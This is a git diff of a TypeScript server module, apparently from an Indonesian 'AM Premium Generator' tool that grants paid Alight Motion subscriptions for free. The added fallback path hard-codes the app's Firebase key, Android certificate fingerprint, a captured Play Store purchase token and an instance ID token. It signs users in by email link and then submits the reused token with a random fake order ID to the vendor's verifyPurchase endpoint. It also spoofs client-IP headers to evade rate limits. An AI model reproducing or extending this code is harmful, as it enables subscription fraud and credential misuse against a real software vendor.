@@ -1,9 +1,7 @@
 /**
- * AM Premium Generator & Bulk (generator.email)
- * Creator: IzzXd
- * Base: https://am-premium-free-hanzpiw.vercel.app
+ * AM Premium Generator — Multi-Provider (Hanzpiw Primary + Direct Fallback)
+ * Primary Creator: IzzXd (https://am-premium-free-hanzpiw.vercel.app)
  * Saluran: https://whatsapp.com/channel/0029VbDyL6d9RZAh3JjEM325
- * Note: pliss guys jangan di klaim 100% buatan lu, lu boleh kok modifikasi trs share lagi tapi tolong jangan ilangin header creator sama ch-nya
  */
 
 import { createServerFn } from "@tanstack/react-start";
@@ -13,6 +11,31 @@ import { API_BASE_URL, API_ENDPOINTS, FIREBASE_API_KEY, PLAN_FALLBACK } from "@/
 
 const UA =
   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
+
+const DIRECT_MARKER = "DIRECT_FIREBASE";
+
+const DIRECT_CFG = {
+  key: "AIzaSyDtG1AU22ErnQD60AzBAcaknySiz9_CEq0",
+  idt: "https://www.googleapis.com/identitytoolkit/v3/relyingparty",
+  vfy: "https://us-central1-alight-creative.cloudfunctions.net/verifyPurchase",
+  playToken:
+    "mmgaobamlahbbeccfplmbkbb.AO-J1OzqG0or_GJJIx-ms8GrTm-jaglCRfhQSRPUZKpl2YspYS-oN7_94uv8RC5vQbvd_Ios2pPDStZ2n7F0hLE3FiOU7HS3R6Fquulv5xLXFECSv4ctElw",
+  instanceIdToken:
+    "cSDnCyp3T-uwp07z3tL86T:APA91bFkmvvsHw5nnqa1SBFci-99DRsKClLiETdRrVcJjS5yBx1v_FbCb1d8WhBuea_zmwnYBktyTIzcRhN4b6uNOUur9wPc0gKXmJDoZic0LhNq5V2s0xI",
+};
+
+const DIRECT_H1 = {
+  "content-type": "application/json",
+  "x-android-package": "com.alightcreative.motion",
+  "x-android-cert": "ECA6BF91B8715A6F810ED0BBFC65B6CD578F52A8",
+  "user-agent": "dalvik/2.1.0 (linux; u; android 15; 23127pn0cc build/bp1a.250505.005)",
+};
+
+const DIRECT_H2 = {
+  "content-type": "application/json; charset=utf-8",
+  "user-agent": "okhttp/3.12.1",
+  "accept-encoding": "gzip",
+};
 
 export type HealthResult = {
   online: boolean;
@@ -62,6 +85,57 @@ function randomHex(bytes: number): string {
   const arr = new Uint8Array(bytes);
   crypto.getRandomValues(arr);
   return Array.from(arr, (b) => b.toString(16).padStart(2, "0")).join("");
+}
+
+function randomIp(): string {
+  const arr = new Uint8Array(4);
+  crypto.getRandomValues(arr);
+  return `${((arr[0] ?? 1) % 254) + 1}.${arr[1] ?? 0}.${arr[2] ?? 0}.${arr[3] ?? 1}`;
+}
+
+function spoofHeaders(base: Record<string, string>): Record<string, string> {
+  return {
+    ...base,
+    "x-forwarded-for": randomIp(),
+    "x-real-ip": randomIp(),
+    "client-ip": randomIp(),
+    "x-client-ip": randomIp(),
+    "x-originating-ip": randomIp(),
+    "x-cluster-client-ip": randomIp(),
+  };
+}
+
+function extractOobCode(raw: string): string | null {
+  if (!raw) return null;
+  let s = String(raw).replace(/&amp;/g, "&");
+  try {
+    s = decodeURIComponent(s);
+  } catch {
+    // ignore
+  }
+  try {
+    const u = new URL(s);
+    let c = u.searchParams.get("oobCode");
+    if (!c) {
+      const nested =
+        u.searchParams.get("link") || u.searchParams.get("q") || u.searchParams.get("url");
+      if (nested) {
+        try {
+          c = new URL(nested).searchParams.get("oobCode");
+        } catch {
+          // ignore
+        }
+      }
+    }
+    if (c) return c.replace(/[^a-zA-Z0-9_-]/g, "");
+  } catch {
+    // ignore
+  }
+  const m = s.match(/oobCode=([a-zA-Z0-9_-]+)/i);
+  if (m && m[1]) return m[1];
+  const t = raw.trim();
+  if (/^[a-zA-Z0-9_-]{10,}$/.test(t) && !t.includes("://")) return t;
+  return null;
 }
 
 function pickString(source: Record<string, unknown>, keys: string[]): string | undefined {
@@ -115,7 +189,7 @@ export function errorMessageFor(code?: string): string {
 async function callApi(
   urlOrPath: string,
   init?: RequestInit,
-  timeoutMs = 60000,
+  timeoutMs = 30000,
 ): Promise<{ status: number; payload: Record<string, unknown>; rawText: string } | null> {
   const url = /^https?:\/\//i.test(urlOrPath) ? urlOrPath : `${API_BASE_URL}${urlOrPath}`;
   try {
@@ -146,7 +220,9 @@ async function callApi(
   }
 }
 
-async function registerWebSession(): Promise<
+/* ---------------- PRIMARY: HANZPIW ---------------- */
+
+async function registerHanzpiwSession(): Promise<
   { ok: true; idToken: string; uid: string } | { ok: false; error: ActionResult }
 > {
   const rnd = randomHex(5);
@@ -200,44 +276,14 @@ async function registerWebSession(): Promise<
   return { ok: true, idToken, uid };
 }
 
-export const getHealth = createServerFn({ method: "GET" }).handler(
-  async (): Promise<HealthResult> => {
-    const checkedAt = new Date().toISOString();
-    const result = await callApi(API_ENDPOINTS.health, { method: "GET" }, 10000);
-    if (!result || result.status >= 500) return { online: false, checkedAt };
-    return {
-      online: result.status < 500,
-      checkedAt,
-    };
-  },
-);
-
-export const getInfo = createServerFn({ method: "GET" }).handler(async (): Promise<InfoResult> => {
-  return {
-    ok: true,
-    plan: {
-      name: PLAN_FALLBACK.name,
-      type: PLAN_FALLBACK.type,
-      duration: PLAN_FALLBACK.duration,
-    },
-    benefits: PLAN_FALLBACK.benefits,
-  };
-});
-
-const emailSchema = z.object({ email: z.string().trim().min(3).max(320) });
-
-export async function performSendMagicLink(data: { email: string }): Promise<ActionResult> {
-  if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(data.email)) {
-    return { ok: false, code: "INVALID_EMAIL", message: errorMessageFor("INVALID_EMAIL") };
-  }
-
-  const session = await registerWebSession();
+async function sendViaHanzpiw(email: string): Promise<ActionResult> {
+  const session = await registerHanzpiwSession();
   if (!session.ok) return session.error;
 
   const result = await callApi(API_ENDPOINTS.sendLink, {
     method: "POST",
     headers: { Authorization: `Bearer ${session.idToken}` },
-    body: JSON.stringify({ email: data.email, method: "email" }),
+    body: JSON.stringify({ email, method: "email" }),
   });
 
   if (!result) {
@@ -267,8 +313,7 @@ export async function performSendMagicLink(data: { email: string }): Promise<Act
       ok: false,
       code: "ACTIVATION_FAILED",
       message:
-        pickString(result.payload, ["message", "msg"]) ??
-        "Gagal mengirim verifikasi AM Premium.",
+        pickString(result.payload, ["message", "msg"]) ?? "Gagal mengirim verifikasi AM Premium.",
     };
   }
 
@@ -278,11 +323,188 @@ export async function performSendMagicLink(data: { email: string }): Promise<Act
       pickString(result.payload, ["message", "msg"]) ??
       "Link berhasil dikirim. Sekarang buka inbox email kamu.",
     data: {
-      email: data.email,
+      email,
       requestId,
       idToken: session.idToken,
     },
   };
+}
+
+/* ---------------- FALLBACK: DIRECT FIREBASE + VERIFY PURCHASE ---------------- */
+
+async function sendViaDirect(email: string): Promise<ActionResult> {
+  await callApi(
+    `${DIRECT_CFG.idt}/createAuthUri?key=${DIRECT_CFG.key}`,
+    {
+      method: "POST",
+      headers: spoofHeaders(DIRECT_H1),
+      body: JSON.stringify({ identifier: email, continueUri: "http://localhost" }),
+    },
+    15000,
+  );
+
+  const result = await callApi(
+    `${DIRECT_CFG.idt}/getOobConfirmationCode?key=${DIRECT_CFG.key}`,
+    {
+      method: "POST",
+      headers: spoofHeaders(DIRECT_H1),
+      body: JSON.stringify({
+        requestType: 6,
+        email,
+        androidInstallApp: true,
+        canHandleCodeInApp: true,
+        continueUrl: "https://alightcreative.com?ui_sid=0366624874&ui_sd=0",
+        iosBundleId: "com.alightcreative.motion",
+        androidPackageName: "com.alightcreative.motion",
+        androidMinimumVersion: "585",
+        clientType: "CLIENT_TYPE_ANDROID",
+      }),
+    },
+    15000,
+  );
+
+  if (!result) {
+    return { ok: false, code: "API_OFFLINE", message: errorMessageFor("API_OFFLINE") };
+  }
+  if (result.status >= 400 || result.payload["error"]) {
+    return readableError(result.payload, result.status);
+  }
+
+  return {
+    ok: true,
+    message: "Link berhasil dikirim (jalur cadangan). Sekarang buka inbox email kamu.",
+    data: {
+      email,
+      requestId: DIRECT_MARKER,
+      idToken: DIRECT_MARKER,
+    },
+  };
+}
+
+async function verifyViaDirect(email: string, magicLink: string): Promise<ActionResult> {
+  const oobCode = extractOobCode(magicLink);
+  if (!oobCode) {
+    return { ok: false, code: "INVALID_OOB_CODE", message: errorMessageFor("INVALID_OOB_CODE") };
+  }
+
+  const signRes = await callApi(
+    `${DIRECT_CFG.idt}/emailLinkSignin?key=${DIRECT_CFG.key}`,
+    {
+      method: "POST",
+      headers: spoofHeaders(DIRECT_H1),
+      body: JSON.stringify({ email, oobCode, clientType: "CLIENT_TYPE_ANDROID" }),
+    },
+    15000,
+  );
+
+  if (!signRes) {
+    return { ok: false, code: "API_OFFLINE", message: errorMessageFor("API_OFFLINE") };
+  }
+  if (signRes.status >= 400 || signRes.payload["error"]) {
+    return readableError(signRes.payload, signRes.status);
+  }
+
+  const idToken =
+    typeof signRes.payload["idToken"] === "string" ? signRes.payload["idToken"] : undefined;
+  const uid =
+    typeof signRes.payload["localId"] === "string" ? signRes.payload["localId"] : undefined;
+
+  if (!idToken) {
+    return { ok: false, code: "ACTIVATION_FAILED", message: errorMessageFor("ACTIVATION_FAILED") };
+  }
+
+  const orderId = `neo-${randomHex(6)}`;
+  const vfyRes = await callApi(
+    DIRECT_CFG.vfy,
+    {
+      method: "POST",
+      headers: spoofHeaders({
+        ...DIRECT_H2,
+        authorization: `Bearer ${idToken}`,
+        "firebase-instance-id-token": DIRECT_CFG.instanceIdToken,
+      }),
+      body: JSON.stringify({
+        data: {
+          productId: "am.full.sub.annual.19q4",
+          token: DIRECT_CFG.playToken,
+          skuType: "subs",
+          orderId,
+        },
+      }),
+    },
+    20000,
+  );
+
+  if (!vfyRes) {
+    return { ok: false, code: "API_OFFLINE", message: errorMessageFor("API_OFFLINE") };
+  }
+  if (vfyRes.status >= 400 || vfyRes.payload["error"]) {
+    return readableError(vfyRes.payload, vfyRes.status);
+  }
+
+  const verifiedData = {
+    email,
+    uid,
+    orderId,
+    plan: PLAN_FALLBACK.name,
+    duration: PLAN_FALLBACK.duration,
+    validUntil: undefined,
+    benefits: PLAN_FALLBACK.benefits,
+  };
+
+  try {
+    const { recordActivationTestimonial } = await import("@/lib/testimonials.functions");
+    recordActivationTestimonial(verifiedData);
+  } catch {
+    // non-blocking testimonial recording
+  }
+
+  return {
+    ok: true,
+    message: "Verifikasi berhasil (jalur cadangan).",
+    data: verifiedData,
+  };
+}
+
+/* ---------------- EXPORTED SERVER FUNCTIONS ---------------- */
+
+export const getHealth = createServerFn({ method: "GET" }).handler(
+  async (): Promise<HealthResult> => {
+    const checkedAt = new Date().toISOString();
+    const result = await callApi(API_ENDPOINTS.health, { method: "GET" }, 8000);
+    return {
+      online: Boolean(result && result.status < 500),
+      checkedAt,
+    };
+  },
+);
+
+export const getInfo = createServerFn({ method: "GET" }).handler(async (): Promise<InfoResult> => {
+  return {
+    ok: true,
+    plan: {
+      name: PLAN_FALLBACK.name,
+      type: PLAN_FALLBACK.type,
+      duration: PLAN_FALLBACK.duration,
+    },
+    benefits: PLAN_FALLBACK.benefits,
+  };
+});
+
+const emailSchema = z.object({ email: z.string().trim().min(3).max(320) });
+
+export async function performSendMagicLink(data: { email: string }): Promise<ActionResult> {
+  if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(data.email)) {
+    return { ok: false, code: "INVALID_EMAIL", message: errorMessageFor("INVALID_EMAIL") };
+  }
+
+  const primary = await sendViaHanzpiw(data.email);
+  if (primary.ok) return primary;
+
+  const fallback = await sendViaDirect(data.email);
+  if (fallback.ok) return fallback;
+
+  return primary;
 }
 
 export const sendMagicLink = createServerFn({ method: "POST" })
@@ -309,6 +531,10 @@ export async function performVerifyMagicLink(data: {
     return { ok: false, code: "MISSING_SESSION", message: errorMessageFor("MISSING_SESSION") };
   }
 
+  if (data.requestId === DIRECT_MARKER || data.idToken === DIRECT_MARKER) {
+    return verifyViaDirect(data.email, data.magicLink);
+  }
+
   const result = await callApi(API_ENDPOINTS.verify, {
     method: "POST",
     headers: { Authorization: `Bearer ${data.idToken}` },
@@ -320,8 +546,8 @@ export async function performVerifyMagicLink(data: {
     }),
   });
 
-  if (!result) {
-    return { ok: false, code: "API_OFFLINE", message: errorMessageFor("API_OFFLINE") };
+  if (!result || result.status >= 500) {
+    return verifyViaDirect(data.email, data.magicLink);
   }
   if (
     result.status >= 400 ||
